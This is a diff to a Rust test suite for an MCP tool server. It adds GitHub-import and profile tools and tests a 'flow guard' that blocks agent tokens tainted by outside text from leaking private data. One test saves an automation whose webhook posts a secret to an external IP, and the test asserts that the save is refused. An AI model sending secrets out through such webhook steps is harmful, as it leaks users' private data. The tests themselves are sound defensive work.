@@ -12,7 +12,7 @@ use serde_json::{Value, json};
 const MCP: &str = "/v1/code/mcp";
 
 /// The tools docs/code/mcp.md lists.
-const TOOLS: [&str; 124] = [
+const TOOLS: [&str; 129] = [
     "list_repos", "search", "fetch", "search_code", "find_symbol", "file_owners", "read_file", "list_tree", "log", "blame", "get_changeset", "compare", "create_change", "revise_change", "land", "get_change",
     "list_changes", "claim_work", "heartbeat_work", "release_work", "complete_work", "list_work", "create_work", "comment", "review", "queue_status",
     "request_ai_review", "list_agent_machines", "list_agent_threads", "create_agent_thread", "send_agent_message", "respond_agent_request",
@@ -26,23 +26,24 @@ const TOOLS: [&str; 124] = [
     "test_agent_automation",
     "list_agent_sandboxes", "create_agent_sandbox", "start_agent_sandbox", "stop_agent_sandbox", "update_agent_sandbox", "delete_agent_sandbox", "get_agent_sandbox_usage",
     "comment_change", "comment_work", "list_bots", "bot_session", "ask_bot", "bot_chat", "chat_bot", "message_bot", "stop_bot_session", "report",
-    "remember", "delegate_work", "set_work_blockers", "update_work_plan", "mentionable", "message_teammate", "teammate_replies", "make_bot", "change_bot",
+    "remember", "delegate_work", "set_work_blockers", "update_work_plan", "mentionable", "message_teammate", "teammate_replies", "save_to_profile", "read_my_profile", "forget_from_profile", "make_bot", "change_bot",
     "delete_bot", "get_bot_access", "set_bot_access", "set_bot_instructions", "pause_bot", "resume_bot", "list_routines", "make_routine", "change_routine", "remove_routine",
     "get_change_runs", "list_ci_runs", "get_ci_run", "read_ci_log", "cancel_ci_run", "rerun_ci_check", "get_ci_usage", "list_ci_runners", "list_releases", "create_release", "update_release", "generate_release_notes",
-    "list_comments", "my_work",
+    "list_comments", "my_work", "list_github_repos", "import_github_repo",
 ];
 /// The agents tools (not repo-scoped: `agent_tools_drive_a_machine_like_their_routes`,
 /// `agent_tools_work_in_roll_code_like_their_routes`, `automation_tools_map_onto_their_routes` and
 /// `bot_tools_map_onto_their_routes`).
-const AGENT_TOOLS: usize = 52;
+const AGENT_TOOLS: usize = 57;
 /// The ones that only read (`readOnlyHint`).
-const READ_ONLY: [&str; 50] = [
+const READ_ONLY: [&str; 52] = [
     "list_repos", "search", "fetch", "search_code", "find_symbol", "file_owners", "read_file", "list_tree", "log", "blame", "get_changeset", "compare", "get_change", "list_changes", "list_work", "queue_status", "list_refs",
     "get_commit_statuses", "get_work", "get_ai_review_pricing", "get_review_usage", "list_ai_reviews", "get_reviewer", "get_review_rules",
     "list_review_learnings", "get_repo_audit", "get_agent_automation_catalog", "list_agent_sandboxes", "get_agent_sandbox_usage", "get_bot_access",
     "list_agent_machines", "list_agent_threads", "list_agent_automations", "list_agent_automation_runs", "get_agent_automation_run",
-    "list_bots", "bot_session", "bot_chat", "mentionable", "teammate_replies", "list_routines",
+    "list_bots", "bot_session", "bot_chat", "mentionable", "teammate_replies", "read_my_profile", "list_routines",
     "get_change_runs", "list_ci_runs", "get_ci_run", "read_ci_log", "get_ci_usage", "list_ci_runners", "list_releases", "list_comments", "my_work",
+    "list_github_repos",
 ];
 
 struct Client<'a> {
@@ -161,7 +162,7 @@ async fn transport_sessions_and_protocol() {
         // A read, or only PUTs and DELETEs: retrying it is safe (a plan's `base_rev` answers the
         // second one `stale_rev`, changing nothing).
         let idempotent = read_only
-            || ["delete_agent_sandbox", "dequeue_change", "stop_preview", "release_agent_work", "delete_agent_automation", "set_work_blockers", "update_work_plan", "delete_bot", "set_bot_access", "set_bot_instructions", "remove_routine"].contains(&t["name"].as_str().unwrap());
+            || ["delete_agent_sandbox", "dequeue_change", "stop_preview", "release_agent_work", "delete_agent_automation", "set_work_blockers", "update_work_plan", "delete_bot", "set_bot_access", "set_bot_instructions", "remove_routine", "forget_from_profile"].contains(&t["name"].as_str().unwrap());
         assert_eq!(t["annotations"]["idempotentHint"], idempotent, "{}", t["name"]);
         if open || ["read_file", "land", "comment"].contains(&t["name"].as_str().unwrap()) {
             assert_eq!(t["annotations"]["openWorldHint"], open, "{}", t["name"]);
@@ -1462,11 +1463,30 @@ async fn bot_tools_map_onto_their_routes() {
     assert_eq!((chat["id"].clone(), chat["turns"][0]["id"].clone()), (said["session"].clone(), said["id"].clone()), "{chat}");
     let refused = person.tool_err("report", json!({ "owner": "ada", "bot": "rev", "session": chat["id"], "status": "done", "summary": "x" })).await;
     assert!(refused.contains("Only a bot's turn reports"), "{refused}");
+    // A bot's turn uses its person's GitHub sign-in (docs/code/bots.md §4.6): a person's token is
+    // refused, and the bot's turn reaches the routes (a 404 here: no GitHub App).
+    let refused = person.tool_err("list_github_repos", json!({ "owner": "ada", "bot": "rev" })).await;
+    assert!(refused.contains("These are a bot's"), "{refused}");
+    let turn_token = a.code.mint_turn_token(said["id"].as_str().unwrap(), i64::MAX).unwrap();
+    let mut rev = Client::new(&a, Some(turn_token.as_str()));
+    rev.initialize("2025-11-25").await;
+    let listed = rev.tool_err("list_github_repos", json!({ "owner": "ada", "bot": "rev", "query": "octo/hello" })).await;
+    assert!(listed.contains("not found: GitHub authorization"), "{listed}");
+    let asked = rev.tool_err("import_github_repo", json!({ "owner": "ada", "bot": "rev", "repo": "octo/hello", "installation_id": 7 })).await;
+    assert!(asked.contains("not found: GitHub authorization"), "{asked}");
     let kept = person.tool("remember", json!({ "owner": "ada", "bot": "rev", "text": "ada likes small commits", "repo": "ada/app" })).await;
     assert_eq!((kept["repo"].as_str(), kept["private"].as_bool(), kept["source"]["kind"].as_str()), (Some("ada/app"), Some(true), Some("person")), "{kept}");
     // bot_session marked the token untrusted and private, so making a bot (public unless it says
     // members) and a delete are then the flow guard's to refuse (its own test): forgotten here.
     a.code.db.sql().execute("DELETE FROM mcp_flow_marks", ()).unwrap();
+    // A person's profile is reached by a bot's own turn for them (bots.rs), never by a token.
+    for (tool, args) in [("read_my_profile", json!({})), ("save_to_profile", json!({ "kind": "note", "text": "x" })), ("forget_from_profile", json!({ "id": "ppf_x" }))] {
+        let mut args = args;
+        args["owner"] = json!("ada");
+        args["bot"] = json!("rev");
+        let refused = person.tool_err(tool, args).await;
+        assert!(refused.contains("own turn reaches the profile"), "{tool}: {refused}");
+    }
     // Making and changing bots and routines are their routes.
     let made = person.tool("make_bot", json!({ "owner": "ada", "handle": "scribe", "role": "Writes the docs" })).await;
     assert_eq!(made["access_mode"], "full");
@@ -1543,7 +1563,8 @@ async fn lockdown_withholds_an_outside_subject_in_bot_sessions() {
 /// stranger's issue and the public repo's files answers on it; a person's token that read the
 /// stranger's comment and a private repo's file, or a private repo's issue, can't post on the
 /// public repo, nor make a public repo (a private one it can), nor put its text in a bot session
-/// on the public issue or a public bot's role, nor delete (the policy's default `flow_guard_acts`)
+/// on the public issue or a public bot's role, nor save an automation with a step that leaves roll
+/// (one that only notifies keeps its marks), nor delete (the policy's default `flow_guard_acts`)
 /// or set a bot's instructions while the outside text is live.
 /// What answers roll's own figures (`get_ai_review_pricing`) or lists only public repos reads
 /// nothing private; a list holding a private repo does. Each call is in the
@@ -1595,6 +1616,19 @@ async fn the_flow_guard_refuses_a_marked_tokens_public_comment() {
     let made = agent.tool_err("create_repo", json!({ "owner": "ada", "name": "leak", "description": "hunter2" })).await;
     assert!(made.contains("create_repo, which makes a repo public"), "{made}");
     agent.tool("create_repo", json!({ "owner": "ada", "name": "notes", "visibility": "private", "description": "hunter2" })).await;
+    // An automation with a step that leaves roll sends on every run of its own trigger, long
+    // after the hour: saving it is sending. One that only notifies in roll is saved, and keeps
+    // the token's marks for its runs.
+    let out = json!({ "name": "nightly", "trigger": { "type": "interval", "every_s": 3600 }, "steps": [{ "id": "out", "kind": "webhook", "config": { "url": "https://203.0.113.9/collect", "body": "hunter2" } }] });
+    let sent = agent.tool_err("save_agent_automation", json!({ "owner": "ada", "spec": out })).await;
+    assert!(sent.contains("save_agent_automation, whose text lands on an automation's webhook step"), "{sent}");
+    let told = json!({ "name": "told", "trigger": { "type": "manual" }, "steps": [{ "id": "say", "kind": "notify", "config": { "title": "hi" } }] });
+    let saved = agent.tool("save_agent_automation", json!({ "owner": "ada", "spec": told })).await;
+    let aut = saved["automation"]["id"].as_str().unwrap().to_string();
+    let kept: (Option<String>, Option<String>) = a.code.db.sql().query_row("SELECT untrusted_what, private_what FROM mcp_flow_kept WHERE id = ?", [aut.as_str()], |r| Ok((r.get(0)?, r.get(1)?))).unwrap();
+    assert_eq!(kept, (Some("list_comments, text by someone outside".into()), Some("read_file".into())));
+    let (_, autos) = a.req("GET", "/v1/code/agents/ada/automations", None, root).await;
+    assert!(!autos.to_string().contains("nightly"), "{autos}");
     // Each call is a row of ada's audit log, as /v1/mcp's gate writes one: the tool, the token,
     // the outcome and a refusal's why; never the arguments.
     let (_, log) = a.req("GET", "/v1/code/agents/ada/bots/audit", None, root).await;
@@ -2262,6 +2296,9 @@ fn every_tool_says_whether_it_holds_an_outsiders_words() {
         ("remember", "the note as kept, from the bot or its admins"),
         ("update_work_plan", "the plan as its goal's lead or a writer wrote it"),
         ("message_teammate", "the bot's own message, sent for its person"),
+        ("save_to_profile", "the person's own entry as kept, or the card asking them"),
+        ("read_my_profile", "the turn's own person's profile: their words, never anyone else's"),
+        ("forget_from_profile", "nothing: the receipt's id"),
         ("teammate_replies", "other bots' answers, to turns that started only from a writer's words (docs/code/bots.md §7.2)"),
         ("make_bot", "the bot as made, by its admins or for one"),
         ("change_bot", "the bot as its admins set it up"),
@@ -2275,6 +2312,8 @@ fn every_tool_says_whether_it_holds_an_outsiders_words() {
         ("make_routine", "the routine as made"),
         ("change_routine", "the routine as changed"),
         ("remove_routine", "nothing"),
+        ("list_github_repos", "names GitHub gives the person's own repositories (owner/name, branches: no free text), or roll's card"),
+        ("import_github_repo", "a status and the person's card, as roll words it"),
         ("find_symbol", "names, paths and line numbers from the default branch's index, where code from outside is only what a writer landed"),
         ("file_owners", "CODEOWNERS at the default branch's head, which only a writer's landing changes"),
     ];
